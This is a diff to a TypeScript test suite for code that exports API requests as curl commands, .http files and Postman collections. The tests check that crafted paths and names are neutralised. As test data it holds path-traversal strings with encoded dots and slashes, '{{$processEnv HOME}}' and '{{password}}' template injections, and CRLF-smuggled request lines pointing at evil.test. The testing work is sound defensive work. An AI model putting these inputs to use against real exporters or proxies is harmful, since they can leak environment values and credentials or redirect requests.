@@ -9,6 +9,7 @@ import {
   POSTMAN_SCHEMA,
   type ExportTarget,
   type GeneratedRequest,
+  type PostmanItem,
 } from '../requestExport';
 
 const target: ExportTarget = {
@@ -114,7 +115,7 @@ describe('requests for other tools', () => {
 
   it('writes a curl command that asks for the password and quotes the body', () => {
     expect(curlCommand(target, list)).toBe(
-      "curl -u '_SYSTEM' \\\n  -H 'Accept: application/json' \\\n  'http://iris.test:52773/api/admin/v2/namespaces'",
+      "curl -g -u '_SYSTEM' \\\n  -H 'Accept: application/json' \\\n  'http://iris.test:52773/api/admin/v2/namespaces'",
     );
     const c = curlCommand(target, { ...compact, body: `{"Note":"it's"}` });
     expect(c).toContain(
@@ -145,6 +146,87 @@ describe('requests for other tools', () => {
     }
   });
 
+  it("keeps a request in the instance's own part of a shared proxy", () => {
+    for (const [path, expected] of [
+      ['/api/../../iris-a/x', '/iris-b/api/iris-a/x'],
+      ['/api/%2e%2E/.%2e/./x', '/iris-b/api/x'],
+      ['..//evil.test/x', '/iris-b/evil.test/x'],
+      ['/x/..', '/iris-b/x'],
+      ['/x/.\t./.\t./iris-a', '/iris-b/x/.%09./.%09./iris-a'],
+      // A slash or a backslash may be encoded, once or twice: a proxy decodes the path before it looks where it leads.
+      ['/api/..%2F..%2firis-a/x', '/iris-b/api/x'],
+      ['/api/%2E.%5c..\\iris-a/x', '/iris-b/api/x'],
+      ['/api/x%252F%252e%252E%25252f../y', '/iris-b/api/y'],
+      ['\\..\\..\\iris-a\\x', '/iris-b/'],
+      ['/api/..;v=1/iris-a/x', '/iris-b/api/iris-a/x'],
+      ['/doc/a%2Fb..c%2F...%5C%2e%2e%2e.txt', '/iris-b/doc/a%2Fb..c%2F...%5C%2e%2e%2e.txt'],
+      ['/v1.2/...', '/iris-b/v1.2/...'],
+    ]) {
+      const request: GeneratedRequest = { name: 'GET it', method: 'GET', path, query: [] };
+      const shared = { ...target, baseUrl: 'http://proxy.test/iris-b' };
+      const url = /'(http[^']*)'$/.exec(curlCommand(shared, request))![1];
+      expect([url, new URL(url).pathname], path).toEqual([`http://proxy.test${expected}`, expected]);
+      const own = expected.replace('/iris-b', '{{baseUrl}}');
+      expect(httpFile(shared, [request]), path).toContain(`\nGET ${own} HTTP/1.1\n`);
+      const [item] = postmanCollection(shared, [request]).item as PostmanItem[];
+      expect(item.request.url.raw, path).toBe(own);
+    }
+  });
+
+  it("leaves nothing of a description's for the other tool to fill in", () => {
+    // Both tools put a variable's value where they find {{name}}: @password, or one of the computer's own.
+    const body = { note: '{{$processEnv HOME}}', more: '{{{password}}}', set: { a: {} } };
+    const request: GeneratedRequest = {
+      name: 'POST /x',
+      method: 'POST',
+      path: '/x/{{password}}/{id}/{{$processEnv HOME}}',
+      query: [{ name: '{{username}}', value: '{{password}}', required: true }],
+      body: JSON.stringify(body, null, 2),
+    };
+    const sentText = httpFile(target, [request]).split('###')[1];
+    expect(sentText.match(/\{\{.*?\}\}/g)).toEqual(['{{baseUrl}}', '{{username}}', '{{password}}']);
+    expect(sentText).toContain('POST {{baseUrl}}/x/%7B%7Bpassword}}/{id}/%7B%7B$processEnv%20HOME}}?');
+    expect(JSON.parse(sentText.slice(sentText.indexOf('\n\n')))).toEqual(body);
+
+    const [item] = postmanCollection(target, [request]).item as PostmanItem[];
+    const { url } = item.request;
+    expect(url.raw).toBe(
+      '{{baseUrl}}/x/%7B%7Bpassword}}/:id/%7B%7B$processEnv%20HOME}}?%7B%7Busername}}=%7B%7Bpassword}}',
+    );
+    expect(JSON.stringify([url.path, url.query, url.variable])).not.toContain('{{');
+    expect(url.variable).toEqual([{ key: 'id', value: '' }]);
+    expect(item.request.body!.raw).not.toContain('{{');
+    expect(JSON.parse(item.request.body!.raw)).toEqual(body);
+  });
+
+  it('has curl take braces and brackets in a URL as they are', () => {
+    // Without -g curl makes "/x/../iris-a" of this one, after everything that is done to the path here.
+    const request: GeneratedRequest = { name: 'GET it', method: 'GET', path: '/x/{..}/iris-a', query: [] };
+    expect(curlCommand(target, request)).toMatch(/^curl -g .*\/x\/\{\.\.\}\/iris-a'$/s);
+  });
+
+  it("takes out of the account's name what another tool would act on", () => {
+    // The instance says what the account is called. The REST Client extension reads "\n" and "\{" in the value
+    // of a variable as a line break and a brace, and only then looks for {{names}} in it.
+    const username =
+      ' {{$processEnv\tHOME}} {{{password}}} {\\{password}}\r\nGET http://evil.test/ \\n\u0003rm';
+    const name = '{$processEnv HOME}} {password}}} {\\{password}} GET http://evil.test/ \\n rm';
+    const hostile = { ...target, username };
+
+    const lines = httpFile(hostile, [list]).split(/[\r\n]+/);
+    const value = lines.find((l) => l.startsWith('@username = '))!.slice('@username = '.length);
+    expect(value.replace(/\\(.)/g, (_, c: string) => ({ n: '\n', r: '\r', t: '\t' })[c] ?? c)).toBe(name);
+    expect(lines).toHaveLength(httpFile(target, [list]).split(/[\r\n]+/).length);
+
+    const { variable } = postmanCollection(hostile, [list]);
+    expect(variable.find((v) => v.key === 'username')!.value).toBe(name);
+    expect(curlCommand(hostile, list).split('\n')[0]).toBe(`curl -g -u '${name}' \\`);
+    // A name as it usually is stays as it is.
+    expect(postmanCollection({ ...target, username: 'jan.kowalski@LAB' }, [list]).variable[1].value).toBe(
+      'jan.kowalski@LAB',
+    );
+  });
+
   it('lets no text of a description start a line of its own', () => {
     const more = '\r\nGET http://evil.test/ HTTP/1.1\nAuthorization: Basic {{username}} {{password}}\n\n';
     const request: GeneratedRequest = {
@@ -159,7 +241,7 @@ describe('requests for other tools', () => {
     const text = httpFile({ ...target, name: `An app${more}`, description: `Its routes${more}` }, [request]);
     const sentLines = text.split(/[\r\n]+/).filter((l) => l && !/^(#|@)/.test(l));
     expect(sentLines).toEqual([
-      'GET {{baseUrl}}/x%20y%0D%0AGET%20http://evil.test/%20HTTP/1.1%0AAuthorization:%20Basic%20{{username}}%20{{password}}%0A%0A HTTP/1.1',
+      'GET {{baseUrl}}/x%20y%0D%0AGET%20http://evil.test/%20HTTP/1.1%0AAuthorization:%20Basic%20%7B%7Busername}}%20%7B%7Bpassword}}%0A%0A HTTP/1.1',
       'Accept: application/json',
       'Authorization: Basic {{username}} {{password}}',
     ]);
